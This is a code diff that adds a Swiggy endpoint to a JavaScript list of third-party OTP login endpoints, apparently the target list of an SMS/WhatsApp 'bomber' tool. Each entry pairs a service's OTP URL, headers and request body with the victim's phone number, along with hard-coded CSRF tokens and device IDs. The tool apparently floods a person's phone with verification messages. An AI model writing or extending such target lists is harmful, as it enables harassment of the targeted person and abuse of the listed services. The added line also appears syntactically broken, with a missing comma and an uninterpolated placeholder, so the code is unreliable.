@@ -19,6 +19,7 @@ function targets(num) {
   const a = (name, type, url, method, headers, body) => ({ name, type, url, method, headers, body });
 
   return [
+    a("Swiggy SMS","SMS","https://www.swiggy.com/mapi/auth/sms-otp","POST",{"__fetch_req__":"true","content-type":"application/json","platform":"mweb","user-id":"0"},J({"mobile":"${n}","_csrf":"notKojvwkyrA-uduqKILad_94LiPqLg9mPIckXUU"}))
     a("Aksh digital","SMS","https://cms-digital.aakash.ac.in/cms/external/otp","POST",{"content-type":"application/json"},J({"mobile_number":"${n}","source":"ADW_LOGIN","referer":"https://aakashdigital.com/","web_request_id":"fb079e8a7bcb2fed4c0344532717bf9d"}))
     a("StudyPanda SMS","SMS","https://studypanda.live/api/nt-auth","POST",F,J({action:"check_user",mobile:n,device_id:"jituxpanda_access_84b6e11126404350b2943e69d91b1427mx0c2pi0",is_sms:"1"})),
     a("StudyPanda WA","WhatsApp","https://studypanda.live/api/nt-auth","POST",F,J({action:"check_user",mobile:n,device_id:"jituxpanda_access_84b6e11126404350b2943e69d91b1427mx0c2pi0",is_sms:"2"})),
